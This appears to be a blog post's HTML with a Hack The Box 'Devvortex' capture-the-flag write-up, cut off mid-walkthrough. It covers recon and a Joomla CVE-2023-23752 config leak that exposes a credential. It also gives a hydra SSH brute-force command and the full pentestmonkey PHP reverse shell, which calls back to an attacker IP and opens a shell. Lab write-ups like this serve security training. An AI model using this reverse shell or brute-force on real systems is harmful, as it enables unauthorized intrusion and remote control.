@@ -1,0 +1,502 @@
+<!DOCTYPE html> <html lang="en, fr"> <head> <meta http-equiv="Content-Type" content="text/html; charset=UTF-8"> <meta charset="utf-8"> <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no"> <meta http-equiv="X-UA-Compatible" content="IE=edge"> <title> HTB Devvortex Write-up | 0xDoom </title> <meta name="author" content="Tchamiye Lidao TCHENDIE"> <meta name="description" content="A walkthrough of the Devvortex machine, covering a Joomla 4.2.6 unauthenticated info-leak, a template-editor RCE, a bcrypt hash crack, and a privesc via a vulnerable apport-cli sudo rule."> <meta name="keywords" content="cybersecurity, pentest, red team, ctf, write-ups, hack the box, linux, cloud, portfolio"> <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline' https:; style-src 'self' 'unsafe-inline' https:; img-src 'self' data: https:; font-src 'self' data: https:; media-src 'self' https:; frame-src 'self' https:; connect-src 'self' https:;"> <style>
+  :root {
+    --max-content-width: 930px;
+  }
+</style> <link rel="stylesheet" href="/assets/css/tailwind.css?v=50c64c15cbb9fd1ce6056fdb8bcb4b62"> <link defer rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.2.0/css/all.min.css" integrity="sha256-MVopmdyC2tYTiJ8wlktf0uh0v4NgT+vNdyVFepi7Q0c=" crossorigin="anonymous"> <link defer rel="stylesheet" href="https://cdn.jsdelivr.net/npm/academicons@1.9.5/css/academicons.min.css" integrity="sha256-SzrCOBJbGVFMahewkgjwnApaV2+av1DwMAA+/QGLyZw=" crossorigin="anonymous"> <link defer rel="stylesheet" href="https://cdn.jsdelivr.net/npm/scholar-icons@1.0.3/css/scholar-icons.css" integrity="sha256-VY3hHVj/hNX3fYG6wtbA6TcKJQl7+FthzGSyIB64klY=" crossorigin="anonymous"> <link defer rel="stylesheet" type="text/css" href="https://fonts.googleapis.com/css2?family=Geist:wght@300..800&amp;family=Geist+Mono:wght@400..600&amp;family=Material+Icons&amp;display=swap"> <link defer rel="stylesheet" href="/assets/css/jekyll-pygments-themes-github.css?v=591dab5a4e56573bf4ef7fd332894c99" media="" id="highlight_theme_light"> <link rel="shortcut icon" href="data:image/svg+xml,&lt;svg%20xmlns=%22http://www.w3.org/2000/svg%22%20viewBox=%220%200%20100%20100%22&gt;&lt;text%20y=%22.9em%22%20font-size=%2290%22&gt;%F0%9F%91%BE&lt;/text&gt;&lt;/svg&gt;"> <link rel="stylesheet" href="/assets/css/main.css?v=3116ba77db9ee1581d05bb3e86fbf7f1"> <link rel="canonical" href="https://pucci-07.github.io/blog/2026/htb-devvortex-writeup-en/"> <script src="/assets/js/theme.js?v=5286c3e4c334d0ecb8fc0c40ff4fa7ec"></script> <link defer rel="stylesheet" href="/assets/css/jekyll-pygments-themes-native.css?v=5847e5ed4a4568527aa6cfab446049ca" media="none" id="highlight_theme_dark"> <script>
+    initTheme();
+  </script> </head> <body class="fixed-top-nav "> <header> <nav id="navbar" class="navbar navbar-light navbar-expand-sm fixed-top" role="navigation"> <div class="container"> <a class="navbar-brand title font-weight-lighter" href="/"> 0xDoom </a> <button class="navbar-toggler collapsed navbar-toggler-main" type="button" data-nav-toggle="navbarNav" aria-controls="navbarNav" aria-expanded="false" aria-label="Toggle navigation"> <span class="sr-only">Toggle navigation</span> <span class="icon-bar top-bar"></span> <span class="icon-bar middle-bar"></span> <span class="icon-bar bottom-bar"></span> </button> <div class="collapse navbar-collapse navbar-collapse-main" id="navbarNav"> <ul class="navbar-nav navbar-menu-list flex-nowrap"> <li class="nav-item "> <a class="nav-link" href="/">about </a> </li> <li class="nav-item active"> <a class="nav-link" href="/blog/">blog </a> </li> <li class="nav-item "> <a class="nav-link" href="/writeups/">write-ups </a> </li> <li class="nav-item "> <a class="nav-link" href="/projects/">projects </a> </li> <li class="nav-item "> <a class="nav-link" href="/repositories/">repositories </a> </li> <li class="nav-item "> <a class="nav-link" href="/cv/">CV </a> </li> <li class="nav-item "> <a class="nav-link" href="/teaching/">teaching </a> </li> <li class="nav-item"> <button id="search-toggle" type="button" title="Search" aria-label="Open search"> <span class="nav-link">ctrl k <i class="fa-solid fa-magnifying-glass"></i></span> </button> </li> <li class="toggle-container"> <button id="light-toggle" type="button" title="Change theme" aria-label="Change color theme"> <i class="fa-half-sun-moon" id="light-toggle-system"></i> <i class="fa-solid fa-moon" id="light-toggle-dark"></i> <i class="fa-solid fa-sun" id="light-toggle-light"></i> </button> </li> </ul> </div> </div> </nav> <progress id="progress" value="0"> <div class="progress-container"> <span class="progress-bar"></span> </div> </progress> </header> <div class="container mt-5" role="main"> <div class="post"> <header class="post-header"> <h1 class="post-title">HTB Devvortex Write-up</h1> <p class="post-meta"> Created on December 10, 2026 </p> <p class="post-tags"> <a href="/blog/2026"> <i class="fa-solid fa-calendar fa-sm"></i> 2026 </a>   ·   <a href="/blog/tag/htb"> <i class="fa-solid fa-hashtag fa-sm"></i> htb</a>   <a href="/blog/tag/writeup"> <i class="fa-solid fa-hashtag fa-sm"></i> writeup</a>   <a href="/blog/tag/linux"> <i class="fa-solid fa-hashtag fa-sm"></i> linux</a>   <a href="/blog/tag/joomla"> <i class="fa-solid fa-hashtag fa-sm"></i> joomla</a>   <a href="/blog/tag/privesc"> <i class="fa-solid fa-hashtag fa-sm"></i> privesc</a>   ·   <a href="/blog/category/write-ups"> <i class="fa-solid fa-tag fa-sm"></i> Write-ups</a> </p> </header> <article class="post-content"> <div id="markdown-content"> <p>Author : https://profile.hackthebox.com/profile/019c56c9-a8f8-721d-ad7b-fd7b3dd2f9de?utm_medium=copy_url</p> <p>Machine_Url : https://app.hackthebox.com/machines/Devvortex</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/00-htb-machine-card-480.webp 480w,/assets/img/devvortex-writeups/00-htb-machine-card-800.webp 800w,/assets/img/devvortex-writeups/00-htb-machine-card-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/00-htb-machine-card.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>once we have the machind url we can start basic recon with nmap</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/01-nmap-480.webp 480w,/assets/img/devvortex-writeups/01-nmap-800.webp 800w,/assets/img/devvortex-writeups/01-nmap-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/01-nmap.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>what we know here :</p> <ul> <li>the taget server operating sys is linux</li> <li>the ssh 22 port is open</li> <li>the http 80 port is open too</li> <li>the host domain name is devvortex.htb</li> </ul> <p>we can start investigation on the http port (the ssh will give us nothing valuable here ) :</p> <p>te website frontend</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/02-frontend-main-480.webp 480w,/assets/img/devvortex-writeups/02-frontend-main-800.webp 800w,/assets/img/devvortex-writeups/02-frontend-main-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/02-frontend-main.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>we can start various enemeration like manual enumeration,Directory bruteforcing,vhost discovery,nuclei scane just to have an idea of the attack surface</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/03-ffuf-vhost-480.webp 480w,/assets/img/devvortex-writeups/03-ffuf-vhost-800.webp 800w,/assets/img/devvortex-writeups/03-ffuf-vhost-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/03-ffuf-vhost.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>we found one vhost : dev.devvortex.htb let’s add that vhost in the /etc/hosts file</p> <p>the frontend look like this</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/04-dev-vhost-frontend-480.webp 480w,/assets/img/devvortex-writeups/04-dev-vhost-frontend-800.webp 800w,/assets/img/devvortex-writeups/04-dev-vhost-frontend-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/04-dev-vhost-frontend.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>lest’s scan the website with nuclei</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/05-nuclei-scan-480.webp 480w,/assets/img/devvortex-writeups/05-nuclei-scan-800.webp 800w,/assets/img/devvortex-writeups/05-nuclei-scan-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/05-nuclei-scan.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <ul> <li>we have the terappin vuln : CVE-2023-48795 (but we will not use it now)</li> <li>we have the CVE-2023-23752 vuln that affect the target vhost web server</li> <li>we have the technologie that run the website and his version : Jomla 4.2.6</li> </ul> <p>let’s dig into the second CVEwe found</p> <h2 id="joomla-426-is-vulnerable-to-cve-2023-23752">Joomla 4.2.6 is vulnerable to CVE-2023-23752</h2> <p>Joomla 4.2.6 falls within the affected range, Joomla 4.0.0 through 4.2.7. The flaw is an improper access check that can allow unauthorized access to web-service endpoints and expose information.</p> <p>this url http://dev.devvortex.htb/api/index.php/v1/config/application?public=true can leak sensible information about the app configuration or somthing like that</p> <p>one the url waw open on in a browser i found this</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/06-joomla-config-leak-480.webp 480w,/assets/img/devvortex-writeups/06-joomla-config-leak-800.webp 800w,/assets/img/devvortex-writeups/06-joomla-config-leak-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/06-joomla-config-leak.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>a potential user and apotential password for the server let’s try them on the ssh server : lewis:P4ntherg0t1n5r3c0n##</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/07-ssh-lewis-fail-480.webp 480w,/assets/img/devvortex-writeups/07-ssh-lewis-fail-800.webp 800w,/assets/img/devvortex-writeups/07-ssh-lewis-fail-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/07-ssh-lewis-fail.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>the creds doesn’t work so we will try a bruteforce attack using hydra on the target host using the password we found :</p> <div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>hydra <span class="nt">-L</span> /usr/share/wordlists/rockyou.txt <span class="nt">-p</span> <span class="s1">'P4ntherg0t1n5r3c0n##'</span> ssh://<span class="nv">$ip</span>
+</code></pre></div></div> <p>in parralel i’ll try login on the admin endpoint with the creds i found</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/08-joomla-admin-dashboard-480.webp 480w,/assets/img/devvortex-writeups/08-joomla-admin-dashboard-800.webp 800w,/assets/img/devvortex-writeups/08-joomla-admin-dashboard-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/08-joomla-admin-dashboard.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>we have a session with that creds let enumerate the server</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/09-joomla-users-list-480.webp 480w,/assets/img/devvortex-writeups/09-joomla-users-list-800.webp 800w,/assets/img/devvortex-writeups/09-joomla-users-list-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/09-joomla-users-list.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>on the users panel we found another user : logan</p> <p>so let’s try this on the ssh port : logan:P4ntherg0t1n5r3c0n##</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/10-ssh-logan-fail-480.webp 480w,/assets/img/devvortex-writeups/10-ssh-logan-fail-800.webp 800w,/assets/img/devvortex-writeups/10-ssh-logan-fail-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/10-ssh-logan-fail.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>the login failed</p> <p>NB : we are admin on the web server</p> <p>here i think we need to upload a shell to run it and get the shell</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/11-system-dashboard-scheduled-tasks-480.webp 480w,/assets/img/devvortex-writeups/11-system-dashboard-scheduled-tasks-800.webp 800w,/assets/img/devvortex-writeups/11-system-dashboard-scheduled-tasks-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/11-system-dashboard-scheduled-tasks.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>i will generate a reverse-shell in php (joomla execute only php file as code) via the get request</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/12-get-request-task-type-480.webp 480w,/assets/img/devvortex-writeups/12-get-request-task-type-800.webp 800w,/assets/img/devvortex-writeups/12-get-request-task-type-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/12-get-request-task-type.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <div class="language-php highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="cp">&lt;?php</span>
+<span class="c1">// php-reverse-shell - A Reverse Shell implementation in PHP. Comments stripped</span>
+<span class="c1">// to slim it down. RE: https://raw.githubusercontent.com/pentestmonkey/php-reverse-shell/master/php-reverse-shell.php</span>
+<span class="c1">// Copyright (C) 2007 pentestmonkey@pentestmonkey.net</span>
+<span class="nb">set_time_limit</span> <span class="p">(</span><span class="mi">0</span><span class="p">);</span>
+<span class="nv">$VERSION</span> <span class="o">=</span> <span class="s2">"1.0"</span><span class="p">;</span>
+<span class="nv">$ip</span> <span class="o">=</span> <span class="s1">'10.10.14.171'</span><span class="p">;</span>
+<span class="nv">$port</span> <span class="o">=</span> <span class="mi">8000</span><span class="p">;</span>
+<span class="nv">$chunk_size</span> <span class="o">=</span> <span class="mi">1400</span><span class="p">;</span>
+<span class="nv">$write_a</span> <span class="o">=</span> <span class="kc">null</span><span class="p">;</span>
+<span class="nv">$error_a</span> <span class="o">=</span> <span class="kc">null</span><span class="p">;</span>
+<span class="nv">$shell</span> <span class="o">=</span> <span class="s1">'uname -a; w; id; sh -i'</span><span class="p">;</span>
+<span class="nv">$daemon</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span>
+<span class="nv">$debug</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span>
+
+<span class="k">if</span> <span class="p">(</span><span class="nb">function_exists</span><span class="p">(</span><span class="s1">'pcntl_fork'</span><span class="p">))</span> <span class="p">{</span>
+    <span class="nv">$pid</span> <span class="o">=</span> <span class="nb">pcntl_fork</span><span class="p">();</span>
+
+    <span class="k">if</span> <span class="p">(</span><span class="nv">$pid</span> <span class="o">==</span> <span class="o">-</span><span class="mi">1</span><span class="p">)</span> <span class="p">{</span>
+        <span class="nf">printit</span><span class="p">(</span><span class="s2">"ERROR: Can't fork"</span><span class="p">);</span>
+        <span class="k">exit</span><span class="p">(</span><span class="mi">1</span><span class="p">);</span>
+    <span class="p">}</span>
+
+    <span class="k">if</span> <span class="p">(</span><span class="nv">$pid</span><span class="p">)</span> <span class="p">{</span>
+        <span class="k">exit</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>  <span class="c1">// Parent exits</span>
+    <span class="p">}</span>
+    <span class="k">if</span> <span class="p">(</span><span class="nb">posix_setsid</span><span class="p">()</span> <span class="o">==</span> <span class="o">-</span><span class="mi">1</span><span class="p">)</span> <span class="p">{</span>
+        <span class="nf">printit</span><span class="p">(</span><span class="s2">"Error: Can't setsid()"</span><span class="p">);</span>
+        <span class="k">exit</span><span class="p">(</span><span class="mi">1</span><span class="p">);</span>
+    <span class="p">}</span>
+
+    <span class="nv">$daemon</span> <span class="o">=</span> <span class="mi">1</span><span class="p">;</span>
+<span class="p">}</span> <span class="k">else</span> <span class="p">{</span>
+    <span class="nf">printit</span><span class="p">(</span><span class="s2">"WARNING: Failed to daemonise.  This is quite common and not fatal."</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="nb">chdir</span><span class="p">(</span><span class="s2">"/"</span><span class="p">);</span>
+
+<span class="nb">umask</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
+
+<span class="c1">// Open reverse connection</span>
+<span class="nv">$sock</span> <span class="o">=</span> <span class="nb">fsockopen</span><span class="p">(</span><span class="nv">$ip</span><span class="p">,</span> <span class="nv">$port</span><span class="p">,</span> <span class="nv">$errno</span><span class="p">,</span> <span class="nv">$errstr</span><span class="p">,</span> <span class="mi">30</span><span class="p">);</span>
+<span class="k">if</span> <span class="p">(</span><span class="o">!</span><span class="nv">$sock</span><span class="p">)</span> <span class="p">{</span>
+    <span class="nf">printit</span><span class="p">(</span><span class="s2">"</span><span class="nv">$errstr</span><span class="s2"> (</span><span class="nv">$errno</span><span class="s2">)"</span><span class="p">);</span>
+    <span class="k">exit</span><span class="p">(</span><span class="mi">1</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="nv">$descriptorspec</span> <span class="o">=</span> <span class="k">array</span><span class="p">(</span>
+   <span class="mi">0</span> <span class="o">=&gt;</span> <span class="k">array</span><span class="p">(</span><span class="s2">"pipe"</span><span class="p">,</span> <span class="s2">"r"</span><span class="p">),</span>  <span class="c1">// stdin is a pipe that the child will read from</span>
+   <span class="mi">1</span> <span class="o">=&gt;</span> <span class="k">array</span><span class="p">(</span><span class="s2">"pipe"</span><span class="p">,</span> <span class="s2">"w"</span><span class="p">),</span>  <span class="c1">// stdout is a pipe that the child will write to</span>
+   <span class="mi">2</span> <span class="o">=&gt;</span> <span class="k">array</span><span class="p">(</span><span class="s2">"pipe"</span><span class="p">,</span> <span class="s2">"w"</span><span class="p">)</span>   <span class="c1">// stderr is a pipe that the child will write to</span>
+<span class="p">);</span>
+
+<span class="nv">$process</span> <span class="o">=</span> <span class="nb">proc_open</span><span class="p">(</span><span class="nv">$shell</span><span class="p">,</span> <span class="nv">$descriptorspec</span><span class="p">,</span> <span class="nv">$pipes</span><span class="p">);</span>
+
+<span class="k">if</span> <span class="p">(</span><span class="o">!</span><span class="nb">is_resource</span><span class="p">(</span><span class="nv">$process</span><span class="p">))</span> <span class="p">{</span>
+    <span class="nf">printit</span><span class="p">(</span><span class="s2">"ERROR: Can't spawn shell"</span><span class="p">);</span>
+    <span class="k">exit</span><span class="p">(</span><span class="mi">1</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="nb">stream_set_blocking</span><span class="p">(</span><span class="nv">$pipes</span><span class="p">[</span><span class="mi">0</span><span class="p">],</span> <span class="mi">0</span><span class="p">);</span>
+<span class="nb">stream_set_blocking</span><span class="p">(</span><span class="nv">$pipes</span><span class="p">[</span><span class="mi">1</span><span class="p">],</span> <span class="mi">0</span><span class="p">);</span>
+<span class="nb">stream_set_blocking</span><span class="p">(</span><span class="nv">$pipes</span><span class="p">[</span><span class="mi">2</span><span class="p">],</span> <span class="mi">0</span><span class="p">);</span>
+<span class="nb">stream_set_blocking</span><span class="p">(</span><span class="nv">$sock</span><span class="p">,</span> <span class="mi">0</span><span class="p">);</span>
+
+<span class="nf">printit</span><span class="p">(</span><span class="s2">"Successfully opened reverse shell to </span><span class="nv">$ip</span><span class="s2">:</span><span class="nv">$port</span><span class="s2">"</span><span class="p">);</span>
+
+<span class="k">while</span> <span class="p">(</span><span class="mi">1</span><span class="p">)</span> <span class="p">{</span>
+    <span class="k">if</span> <span class="p">(</span><span class="nb">feof</span><span class="p">(</span><span class="nv">$sock</span><span class="p">))</span> <span class="p">{</span>
+        <span class="nf">printit</span><span class="p">(</span><span class="s2">"ERROR: Shell connection terminated"</span><span class="p">);</span>
+        <span class="k">break</span><span class="p">;</span>
+    <span class="p">}</span>
+
+    <span class="k">if</span> <span class="p">(</span><span class="nb">feof</span><span class="p">(</span><span class="nv">$pipes</span><span class="p">[</span><span class="mi">1</span><span class="p">]))</span> <span class="p">{</span>
+        <span class="nf">printit</span><span class="p">(</span><span class="s2">"ERROR: Shell process terminated"</span><span class="p">);</span>
+        <span class="k">break</span><span class="p">;</span>
+    <span class="p">}</span>
+
+    <span class="nv">$read_a</span> <span class="o">=</span> <span class="k">array</span><span class="p">(</span><span class="nv">$sock</span><span class="p">,</span> <span class="nv">$pipes</span><span class="p">[</span><span class="mi">1</span><span class="p">],</span> <span class="nv">$pipes</span><span class="p">[</span><span class="mi">2</span><span class="p">]);</span>
+    <span class="nv">$num_changed_sockets</span> <span class="o">=</span> <span class="nb">stream_select</span><span class="p">(</span><span class="nv">$read_a</span><span class="p">,</span> <span class="nv">$write_a</span><span class="p">,</span> <span class="nv">$error_a</span><span class="p">,</span> <span class="kc">null</span><span class="p">);</span>
+
+    <span class="k">if</span> <span class="p">(</span><span class="nb">in_array</span><span class="p">(</span><span class="nv">$sock</span><span class="p">,</span> <span class="nv">$read_a</span><span class="p">))</span> <span class="p">{</span>
+        <span class="k">if</span> <span class="p">(</span><span class="nv">$debug</span><span class="p">)</span> <span class="nf">printit</span><span class="p">(</span><span class="s2">"SOCK READ"</span><span class="p">);</span>
+        <span class="nv">$input</span> <span class="o">=</span> <span class="nb">fread</span><span class="p">(</span><span class="nv">$sock</span><span class="p">,</span> <span class="nv">$chunk_size</span><span class="p">);</span>
+        <span class="k">if</span> <span class="p">(</span><span class="nv">$debug</span><span class="p">)</span> <span class="nf">printit</span><span class="p">(</span><span class="s2">"SOCK: </span><span class="nv">$input</span><span class="s2">"</span><span class="p">);</span>
+        <span class="nb">fwrite</span><span class="p">(</span><span class="nv">$pipes</span><span class="p">[</span><span class="mi">0</span><span class="p">],</span> <span class="nv">$input</span><span class="p">);</span>
+    <span class="p">}</span>
+
+    <span class="k">if</span> <span class="p">(</span><span class="nb">in_array</span><span class="p">(</span><span class="nv">$pipes</span><span class="p">[</span><span class="mi">1</span><span class="p">],</span> <span class="nv">$read_a</span><span class="p">))</span> <span class="p">{</span>
+        <span class="k">if</span> <span class="p">(</span><span class="nv">$debug</span><span class="p">)</span> <span class="nf">printit</span><span class="p">(</span><span class="s2">"STDOUT READ"</span><span class="p">);</span>
+        <span class="nv">$input</span> <span class="o">=</span> <span class="nb">fread</span><span class="p">(</span><span class="nv">$pipes</span><span class="p">[</span><span class="mi">1</span><span class="p">],</span> <span class="nv">$chunk_size</span><span class="p">);</span>
+        <span class="k">if</span> <span class="p">(</span><span class="nv">$debug</span><span class="p">)</span> <span class="nf">printit</span><span class="p">(</span><span class="s2">"STDOUT: </span><span class="nv">$input</span><span class="s2">"</span><span class="p">);</span>
+        <span class="nb">fwrite</span><span class="p">(</span><span class="nv">$sock</span><span class="p">,</span> <span class="nv">$input</span><span class="p">);</span>
+    <span class="p">}</span>
+
+    <span class="k">if</span> <span class="p">(</span><span class="nb">in_array</span><span class="p">(</span><span class="nv">$pipes</span><span class="p">[</span><span class="mi">2</span><span class="p">],</span> <span class="nv">$read_a</span><span class="p">))</span> <span class="p">{</span>
+        <span class="k">if</span> <span class="p">(</span><span class="nv">$debug</span><span class="p">)</span> <span class="nf">printit</span><span class="p">(</span><span class="s2">"STDERR READ"</span><span class="p">);</span>
+        <span class="nv">$input</span> <span class="o">=</span> <span class="nb">fread</span><span class="p">(</span><span class="nv">$pipes</span><span class="p">[</span><span class="mi">2</span><span class="p">],</span> <span class="nv">$chunk_size</span><span class="p">);</span>
+        <span class="k">if</span> <span class="p">(</span><span class="nv">$debug</span><span class="p">)</span> <span class="nf">printit</span><span class="p">(</span><span class="s2">"STDERR: </span><span class="nv">$input</span><span class="s2">"</span><span class="p">);</span>
+        <span class="nb">fwrite</span><span class="p">(</span><span class="nv">$sock</span><span class="p">,</span> <span class="nv">$input</span><span class="p">);</span>
+    <span class="p">}</span>
+<span class="p">}</span>
+
+<span class="nb">fclose</span><span class="p">(</span><span class="nv">$sock</span><span class="p">);</span>
+<span class="nb">fclose</span><span class="p">(</span><span class="nv">$pipes</span><span class="p">[</span><span class="mi">0</span><span class="p">]);</span>
+<span class="nb">fclose</span><span class="p">(</span><span class="nv">$pipes</span><span class="p">[</span><span class="mi">1</span><span class="p">]);</span>
+<span class="nb">fclose</span><span class="p">(</span><span class="nv">$pipes</span><span class="p">[</span><span class="mi">2</span><span class="p">]);</span>
+<span class="nb">proc_close</span><span class="p">(</span><span class="nv">$process</span><span class="p">);</span>
+
+<span class="k">function</span> <span class="n">printit</span> <span class="p">(</span><span class="nv">$string</span><span class="p">)</span> <span class="p">{</span>
+    <span class="k">if</span> <span class="p">(</span><span class="o">!</span><span class="nv">$daemon</span><span class="p">)</span> <span class="p">{</span>
+        <span class="k">print</span> <span class="s2">"</span><span class="nv">$string</span><span class="se">\n</span><span class="s2">"</span><span class="p">;</span>
+    <span class="p">}</span>
+<span class="p">}</span>
+<span class="cp">?&gt;</span>
+</code></pre></div></div> <p>the php file now we need to start a listener with the attacker port in the resverse-shell.php file</p> <p>once the file is created and the file listener up we we will start a python web server where we can retrieve the reverse-shell file</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/13-python-http-server-480.webp 480w,/assets/img/devvortex-writeups/13-python-http-server-800.webp 800w,/assets/img/devvortex-writeups/13-python-http-server-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/13-python-http-server.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>we have nothing</p> <p>the goal with this process was to execute a distant .php file by the joomla php interpreter but the process failed</p> <p>i think that failed because the the joomla is just getting a file that have a .php inertpreter and whithout this depedance if the execution was succesfull we will have a shell of our own system so i’ll priorityze a system where the target file (reverse-shell) is on the target ip server</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/14-get-request-task-config-480.webp 480w,/assets/img/devvortex-writeups/14-get-request-task-config-800.webp 800w,/assets/img/devvortex-writeups/14-get-request-task-config-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/14-get-request-task-config.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/15-scheduled-tasks-table-480.webp 480w,/assets/img/devvortex-writeups/15-scheduled-tasks-table-800.webp 800w,/assets/img/devvortex-writeups/15-scheduled-tasks-table-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/15-scheduled-tasks-table.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/16-nc-listener-480.webp 480w,/assets/img/devvortex-writeups/16-nc-listener-800.webp 800w,/assets/img/devvortex-writeups/16-nc-listener-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/16-nc-listener.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { n.remove(); });"> </picture> </figure> <p>JOOMLA is a CMS like wordpress and some of the way attacker get a shell is to ejecting code in a user template so let’s try that</p> <figure> <picture> <source class="responsive-img-srcset" srcset="/assets/img/devvortex-writeups/17-system-menu-templates-480.webp 480w,/assets/img/devvortex-writeups/17-system-menu-templates-800.webp 800w,/assets/img/devvortex-writeups/17-system-menu-templates-1400.webp 1400w," type="image/webp" sizes="95vw"></source> <img src="/assets/img/devvortex-writeups/17-system-menu-templates.png" class="img-fluid rounded z-depth-1" width="100%" height="auto" loading="lazy" onerror="this.onerror=null; document.querySelectorAll('.responsive-img-srcset').forEach(function (n) { 